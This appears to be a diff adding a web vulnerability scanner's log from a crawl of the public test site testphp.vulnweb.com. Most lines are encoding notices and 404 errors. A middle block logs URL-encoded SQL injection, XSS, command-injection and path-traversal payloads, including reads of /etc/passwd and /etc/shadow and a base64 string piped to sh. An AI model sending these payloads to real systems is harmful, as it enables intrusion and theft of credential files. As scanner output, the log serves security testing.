@@ -1,0 +1,299 @@
+2024-12-17 00:22:37,502 - INFO - Detected encoding: ascii
+2024-12-17 00:22:38,365 - INFO - Detected encoding: ascii
+2024-12-17 00:22:39,105 - INFO - Detected encoding: utf-8
+2024-12-17 00:22:39,690 - INFO - Detected encoding: ascii
+2024-12-17 00:22:40,264 - INFO - Detected encoding: ascii
+2024-12-17 00:22:41,063 - INFO - Detected encoding: ascii
+2024-12-17 00:22:41,850 - INFO - Detected encoding: ascii
+2024-12-17 00:22:42,452 - INFO - Detected encoding: ascii
+2024-12-17 00:22:43,118 - INFO - Detected encoding: ascii
+2024-12-17 00:22:44,095 - INFO - Detected encoding: ascii
+2024-12-17 00:22:44,805 - ERROR - HTTP error occurred while crawling http://testphp.vulnweb.com/styles.css: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/styles.css
+2024-12-17 00:22:45,431 - INFO - Detected encoding: ascii
+2024-12-17 00:22:46,453 - INFO - Detected encoding: ascii
+2024-12-17 00:22:47,471 - INFO - Detected encoding: ascii
+2024-12-17 00:22:48,668 - INFO - Detected encoding: ascii
+2024-12-17 00:22:49,519 - INFO - Detected encoding: ascii
+2024-12-17 00:22:50,131 - INFO - Detected encoding: ascii
+2024-12-17 00:22:50,774 - ERROR - HTTP error occurred while crawling http://testphp.vulnweb.com/privacy.php: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/privacy.php
+2024-12-17 00:22:51,381 - INFO - Detected encoding: ascii
+2024-12-17 00:22:52,131 - ERROR - HTTP error occurred while crawling http://testphp.vulnweb.com/images/1.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/1.jpg
+2024-12-17 00:22:52,905 - ERROR - HTTP error occurred while crawling http://testphp.vulnweb.com/Details/network-attached-storage-dlink/1/: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/Details/network-attached-storage-dlink/1/
+2024-12-17 00:22:53,560 - ERROR - HTTP error occurred while crawling http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg
+2024-12-17 00:22:54,848 - ERROR - HTTP error occurred while crawling http://testphp.vulnweb.com/Details/web-camera-a4tech/2/: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/Details/web-camera-a4tech/2/
+2024-12-17 00:22:55,671 - ERROR - HTTP error occurred while crawling http://testphp.vulnweb.com/images/3.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/3.jpg
+2024-12-17 00:22:56,496 - ERROR - HTTP error occurred while crawling http://testphp.vulnweb.com/Details/color-printer/3/: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/Details/color-printer/3/
+2024-12-17 00:22:57,087 - INFO - Detected encoding: ascii
+2024-12-17 00:22:57,667 - INFO - Detected encoding: ascii
+2024-12-17 00:22:58,326 - INFO - Detected encoding: utf-8
+2024-12-17 00:22:59,258 - INFO - Detected encoding: ascii
+2024-12-17 00:22:59,767 - INFO - Detected encoding: ascii
+2024-12-17 00:23:00,378 - INFO - Detected encoding: ascii
+2024-12-17 00:23:01,082 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:01,992 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:02,831 - INFO - Detected encoding: ascii
+2024-12-17 00:23:03,576 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:04,267 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:05,205 - INFO - Detected encoding: ascii
+2024-12-17 00:23:06,152 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:07,000 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:07,710 - INFO - Detected encoding: ascii
+2024-12-17 00:23:08,734 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:09,640 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:10,306 - INFO - Detected encoding: ascii
+2024-12-17 00:23:11,151 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:12,109 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:12,890 - INFO - Detected encoding: ascii
+2024-12-17 00:23:13,528 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:14,364 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:15,018 - INFO - Detected encoding: ascii
+2024-12-17 00:23:15,633 - INFO - Detected encoding: ascii
+2024-12-17 00:23:16,249 - INFO - Detected encoding: ascii
+2024-12-17 00:23:17,305 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:18,438 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:19,070 - INFO - Detected encoding: ascii
+2024-12-17 00:23:19,621 - INFO - Detected encoding: ascii
+2024-12-17 00:23:20,239 - INFO - Detected encoding: ascii
+2024-12-17 00:23:20,892 - INFO - Detected encoding: ascii
+2024-12-17 00:23:21,574 - INFO - Detected encoding: ascii
+2024-12-17 00:23:22,193 - INFO - Detected encoding: ascii
+2024-12-17 00:23:23,202 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:24,295 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:25,317 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:26,454 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:27,583 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:28,818 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:29,744 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:30,742 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:31,466 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:32,613 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:33,696 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:34,740 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:35,761 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:36,894 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:38,037 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:39,445 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:40,772 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:42,005 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:43,236 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:44,087 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:45,074 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:45,899 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:46,837 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:47,944 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:49,007 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:49,692 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:50,525 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:51,463 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:52,455 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:53,365 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:54,660 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:55,626 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:56,234 - INFO - Detected encoding: ascii
+2024-12-17 00:23:57,306 - INFO - Detected encoding: utf-8
+2024-12-17 00:23:59,009 - INFO - Detected encoding: utf-8
+2024-12-17 00:24:00,375 - INFO - Detected encoding: utf-8
+2024-12-17 00:24:01,811 - INFO - Detected encoding: utf-8
+2024-12-17 00:24:03,031 - INFO - Detected encoding: utf-8
+2024-12-17 00:24:04,437 - INFO - Detected encoding: utf-8
+2024-12-17 00:24:06,515 - INFO - Detected encoding: utf-8
+2024-12-17 00:24:08,345 - INFO - Detected encoding: utf-8
+2024-12-17 00:24:09,249 - INFO - Detected encoding: utf-8
+2024-12-17 00:24:10,788 - INFO - Detected encoding: utf-8
+2024-12-17 00:24:12,362 - INFO - Detected encoding: utf-8
+2024-12-17 00:24:13,776 - INFO - Detected encoding: utf-8
+2024-12-17 00:24:15,125 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?id=%27+OR+%271%27%3D%271
+2024-12-17 00:24:16,353 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?id=%27+OR+%271%27%3D%271%27+--
+2024-12-17 00:24:17,283 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?id=%27+OR+%271%27%3D%271%27+%2F%2A
+2024-12-17 00:24:18,403 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?id=%27+OR+1%3D1%23
+2024-12-17 00:24:19,220 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?id=%27+OR+%271%27%3D%271%27%23
+2024-12-17 00:24:20,148 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?id=%27+OR+%271%27%3D%271%27+--+-
+2024-12-17 00:24:21,153 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?id=%27+OR+%271%27%3D%271%27+AND+%271%27%3D%271
+2024-12-17 00:24:22,805 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?id=%27+OR+%271%27%3D%271%27+OR+%271%27%3D%271%27
+2024-12-17 00:24:23,834 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?id=%27+OR+%271%27%3D%271%27+OR+1%3D1%23
+2024-12-17 00:24:25,044 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?id=%27+OR+1%3D1+--
+2024-12-17 00:24:26,804 - ERROR - Error testing XSS on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?q=%3Cscript%3Ealert%28%27XSS%27%29%3C%2Fscript%3E
+2024-12-17 00:24:28,028 - ERROR - Error testing XSS on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?q=%3Cimg+src%3Dx+onerror%3Dalert%28%27XSS%27%29%3E
+2024-12-17 00:24:29,459 - ERROR - Error testing XSS on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?q=%3Csvg+onload%3Dalert%28%27XSS%27%29%3E
+2024-12-17 00:24:31,302 - ERROR - Error testing XSS on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?q=%3Cbody+onload%3Dalert%28%27XSS%27%29%3E
+2024-12-17 00:24:33,134 - ERROR - Error testing XSS on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?q=%27%3B+alert%28%27XSS%27%29%3B%2F%2F
+2024-12-17 00:24:35,044 - ERROR - Error testing XSS on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?q=%22%3B+alert%28%27XSS%27%29%3B%2F%2F
+2024-12-17 00:24:36,317 - ERROR - Error testing XSS on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?q=%3Ciframe+src%3D%27javascript%3Aalert%28XSS%29%27%3E
+2024-12-17 00:24:37,690 - ERROR - Error testing XSS on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?q=%3Cinput+type%3D%27text%27+value%3D%27%22+onfocus%3D%27alert%28XSS%29%27%3E
+2024-12-17 00:24:39,145 - ERROR - Error testing XSS on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?q=%3Cmarquee+onstart%3Dalert%28XSS%29%3E
+2024-12-17 00:24:40,292 - ERROR - Error testing XSS on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?q=%3Ca+href%3D%27javascript%3Aalert%28XSS%29%27%3EClick+me%3C%2Fa%3E
+2024-12-17 00:24:41,830 - ERROR - Error testing RCE on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?cmd=%3B+ls
+2024-12-17 00:24:43,081 - ERROR - Error testing RCE on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?cmd=%7C%7C+ls
+2024-12-17 00:24:44,406 - ERROR - Error testing RCE on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?cmd=id
+2024-12-17 00:24:45,632 - ERROR - Error testing RCE on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?cmd=%26+whoami
+2024-12-17 00:24:46,994 - ERROR - Error testing RCE on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?cmd=%7C%7C+whoami
+2024-12-17 00:24:48,344 - ERROR - Error testing RCE on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?cmd=%26%26+whoami
+2024-12-17 00:24:49,645 - ERROR - Error testing RCE on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?cmd=%7C+cat+%2Fetc%2Fpasswd
+2024-12-17 00:24:50,994 - ERROR - Error testing RCE on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?cmd=%26%26+cat+%2Fetc%2Fshadow
+2024-12-17 00:24:52,286 - ERROR - Error testing RCE on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?cmd=%3B+cat+%2Fetc%2Fhosts
+2024-12-17 00:24:53,492 - ERROR - Error testing RCE on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?cmd=%7C+ls+%2Ftmp
+2024-12-17 00:24:55,060 - ERROR - Error testing RCE on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?cmd=%7C+echo+%27YXNo%27+%7C+base64+-d+%7C+sh
+2024-12-17 00:24:56,278 - ERROR - Error testing RCE on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?cmd=%26%26+echo+%27aGk%3D%27+%7C+base64+-d
+2024-12-17 00:24:58,019 - ERROR - Error testing LFI on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?file=..%2F..%2Fetc%2Fpasswd
+2024-12-17 00:24:59,486 - ERROR - Error testing LFI on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?file=..%2F..%2F..%2Fetc%2Fpasswd
+2024-12-17 00:25:00,475 - ERROR - Error testing LFI on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?file=..%2F..%2F..%2F..%2Fetc%2Fpasswd
+2024-12-17 00:25:01,708 - ERROR - Error testing LFI on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?file=%2Fetc%2Fpasswd
+2024-12-17 00:25:03,855 - ERROR - Error testing LFI on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?file=%2Fetc%2Fshadow
+2024-12-17 00:25:04,558 - ERROR - Error testing LFI on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?file=..%2F..%2Fetc%2Fshadow
+2024-12-17 00:25:05,413 - ERROR - Error testing LFI on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?file=..%2F..%2F..%2Fetc%2Fshadow
+2024-12-17 00:25:06,415 - ERROR - Error testing LFI on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?file=..%2F..%2F..%2F..%2Fetc%2Fshadow
+2024-12-17 00:25:07,653 - ERROR - Error testing LFI on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?file=%2Fetc%2Fhosts
+2024-12-17 00:25:08,470 - ERROR - Error testing LFI on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?file=..%2F..%2Fetc%2Fhosts
+2024-12-17 00:25:09,182 - ERROR - Error testing LFI on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?file=..%2F..%2Fetc%2Fpasswd%2500
+2024-12-17 00:25:10,309 - ERROR - Error testing LFI on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?file=%2Fetc%2Fpasswd%2500
+2024-12-17 00:25:11,028 - INFO - Detected encoding: ascii
+2024-12-17 00:25:11,651 - INFO - Detected encoding: ascii
+2024-12-17 00:25:12,266 - INFO - Detected encoding: ascii
+2024-12-17 00:25:12,904 - INFO - Detected encoding: ascii
+2024-12-17 00:25:13,441 - INFO - Detected encoding: ascii
+2024-12-17 00:25:14,203 - INFO - Detected encoding: ascii
+2024-12-17 00:25:14,830 - INFO - Detected encoding: ascii
+2024-12-17 00:25:15,395 - INFO - Detected encoding: ascii
+2024-12-17 00:25:16,056 - INFO - Detected encoding: ascii
+2024-12-17 00:25:17,004 - INFO - Detected encoding: ascii
+2024-12-17 00:25:17,688 - INFO - Detected encoding: ascii
+2024-12-17 00:25:18,606 - INFO - Detected encoding: ascii
+2024-12-17 00:25:19,220 - INFO - Detected encoding: ascii
+2024-12-17 00:25:19,779 - INFO - Detected encoding: ascii
+2024-12-17 00:25:20,556 - INFO - Detected encoding: ascii
+2024-12-17 00:25:21,270 - INFO - Detected encoding: ascii
+2024-12-17 00:25:22,191 - INFO - Detected encoding: ascii
+2024-12-17 00:25:23,063 - INFO - Detected encoding: ascii
+2024-12-17 00:25:23,636 - INFO - Detected encoding: ascii
+2024-12-17 00:25:24,183 - INFO - Detected encoding: ascii
+2024-12-17 00:25:24,847 - INFO - Detected encoding: ascii
+2024-12-17 00:25:25,623 - INFO - Detected encoding: ascii
+2024-12-17 00:25:26,319 - INFO - Detected encoding: ascii
+2024-12-17 00:25:26,984 - INFO - Detected encoding: ascii
+2024-12-17 00:25:27,622 - INFO - Detected encoding: ascii
+2024-12-17 00:25:28,344 - INFO - Detected encoding: ascii
+2024-12-17 00:25:29,093 - INFO - Detected encoding: ascii
+2024-12-17 00:25:30,183 - INFO - Detected encoding: ascii
+2024-12-17 00:25:31,109 - INFO - Detected encoding: ascii
+2024-12-17 00:25:31,670 - INFO - Detected encoding: ascii
+2024-12-17 00:25:32,333 - INFO - Detected encoding: ascii
+2024-12-17 00:25:32,952 - INFO - Detected encoding: ascii
+2024-12-17 00:25:34,231 - INFO - Detected encoding: ascii
+2024-12-17 00:25:35,129 - INFO - Detected encoding: ascii
+2024-12-17 00:25:35,818 - INFO - Detected encoding: ascii
+2024-12-17 00:25:37,452 - INFO - Detected encoding: ascii
+2024-12-17 00:25:38,273 - INFO - Detected encoding: ascii
+2024-12-17 00:25:39,543 - INFO - Detected encoding: ascii
+2024-12-17 00:25:40,073 - INFO - Detected encoding: ascii
+2024-12-17 00:25:40,665 - INFO - Detected encoding: ascii
+2024-12-17 00:25:41,552 - INFO - Detected encoding: ascii
+2024-12-17 00:25:42,878 - INFO - Detected encoding: ascii
+2024-12-17 00:25:43,391 - INFO - Detected encoding: ascii
+2024-12-17 00:25:44,113 - INFO - Detected encoding: ascii
+2024-12-17 00:25:44,931 - INFO - Detected encoding: ascii
+2024-12-17 00:25:45,851 - INFO - Detected encoding: ascii
+2024-12-17 00:25:46,604 - INFO - Detected encoding: ascii
+2024-12-17 00:25:47,253 - INFO - Detected encoding: ascii
+2024-12-17 00:25:47,918 - INFO - Detected encoding: ascii
+2024-12-17 00:25:48,881 - INFO - Detected encoding: ascii
+2024-12-17 00:25:50,264 - INFO - Detected encoding: ascii
+2024-12-17 00:25:51,082 - INFO - Detected encoding: ascii
+2024-12-17 00:25:51,909 - INFO - Detected encoding: ascii
+2024-12-17 00:25:52,709 - INFO - Detected encoding: ascii
+2024-12-17 00:25:53,397 - INFO - Detected encoding: ascii
+2024-12-17 00:25:54,727 - INFO - Detected encoding: ascii
+2024-12-17 00:25:55,703 - INFO - Detected encoding: ascii
+2024-12-17 00:25:56,379 - INFO - Detected encoding: ascii
+2024-12-17 00:25:58,154 - INFO - Detected encoding: ascii
+2024-12-17 00:25:59,027 - INFO - Detected encoding: utf-8
+2024-12-17 00:25:59,959 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:00,776 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:01,457 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:02,309 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:03,007 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:03,811 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:04,516 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:05,377 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:06,542 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:09,036 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:10,089 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:11,406 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:12,682 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:14,063 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:14,877 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:15,638 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:16,636 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:17,586 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:18,790 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:19,590 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:20,817 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:21,538 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:23,082 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:23,963 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:24,737 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:25,359 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:26,612 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:27,405 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:28,098 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:28,813 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:30,074 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:30,699 - INFO - Detected encoding: ascii
+2024-12-17 00:26:31,905 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:32,830 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:33,788 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:34,729 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:35,564 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:36,604 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:37,335 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:38,453 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:39,263 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:40,094 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:40,799 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:41,599 - INFO - Detected encoding: utf-8
+2024-12-17 00:26:42,583 - INFO - Detected encoding: ascii
+2024-12-17 00:26:43,191 - INFO - Detected encoding: ascii
+2024-12-17 00:26:44,023 - INFO - Detected encoding: ascii
+2024-12-17 00:26:44,661 - INFO - Detected encoding: ascii
+2024-12-17 00:26:45,238 - INFO - Detected encoding: ascii
+2024-12-17 00:26:45,859 - INFO - Detected encoding: ascii
+2024-12-17 00:26:46,764 - INFO - Detected encoding: ascii
+2024-12-17 00:26:47,492 - INFO - Detected encoding: ascii
+2024-12-17 00:26:48,208 - INFO - Detected encoding: ascii
+2024-12-17 00:26:48,945 - INFO - Detected encoding: ascii
+2024-12-17 00:26:49,648 - INFO - Detected encoding: ascii
+2024-12-17 00:26:50,714 - INFO - Detected encoding: ascii
+2024-12-17 00:26:51,492 - INFO - Detected encoding: ascii
+2024-12-17 00:26:52,516 - INFO - Detected encoding: ascii
+2024-12-17 00:26:53,530 - INFO - Detected encoding: ascii
+2024-12-17 00:26:54,748 - INFO - Detected encoding: ascii
+2024-12-17 00:26:55,964 - INFO - Detected encoding: ascii
+2024-12-17 00:26:56,813 - INFO - Detected encoding: ascii
+2024-12-17 00:26:57,418 - INFO - Detected encoding: ascii
+2024-12-17 00:26:58,667 - INFO - Detected encoding: ascii
+2024-12-17 00:26:59,525 - INFO - Detected encoding: ascii
+2024-12-17 00:27:00,906 - INFO - Detected encoding: ascii
+2024-12-17 00:27:01,954 - INFO - Detected encoding: ascii
+2024-12-17 00:27:02,956 - INFO - Detected encoding: ascii
+2024-12-17 00:27:03,670 - INFO - Detected encoding: ascii
+2024-12-17 00:27:06,964 - INFO - Detected encoding: ascii
+2024-12-17 00:27:09,609 - INFO - Detected encoding: ascii
+2024-12-17 00:27:12,074 - INFO - Detected encoding: ascii
+2024-12-17 00:27:15,574 - INFO - Detected encoding: ascii
+2024-12-17 00:27:18,346 - INFO - Detected encoding: ascii
+2024-12-17 00:27:20,975 - INFO - Detected encoding: ascii
+2024-12-17 00:27:23,530 - INFO - Detected encoding: ascii
+2024-12-17 00:27:25,796 - INFO - Detected encoding: ascii
+2024-12-17 00:27:27,682 - INFO - Detected encoding: ascii
+2024-12-17 00:27:30,402 - INFO - Detected encoding: ascii
+2024-12-17 00:27:31,781 - INFO - Detected encoding: ascii
+2024-12-17 00:27:32,859 - INFO - Detected encoding: ascii
+2024-12-17 00:27:33,476 - INFO - Detected encoding: ascii
+2024-12-17 00:27:34,323 - INFO - Detected encoding: ascii
+2024-12-17 00:27:34,850 - INFO - Detected encoding: ascii
+2024-12-17 00:27:35,660 - INFO - Detected encoding: ascii
+2024-12-17 00:27:36,652 - INFO - Detected encoding: ascii
+2024-12-17 00:27:37,472 - INFO - Detected encoding: ascii
+2024-12-17 00:27:38,866 - INFO - Detected encoding: ascii
+2024-12-17 00:27:39,704 - INFO - Detected encoding: ascii
+2024-12-17 00:27:41,076 - INFO - Detected encoding: ascii
+2024-12-17 00:27:42,897 - INFO - Detected encoding: ascii
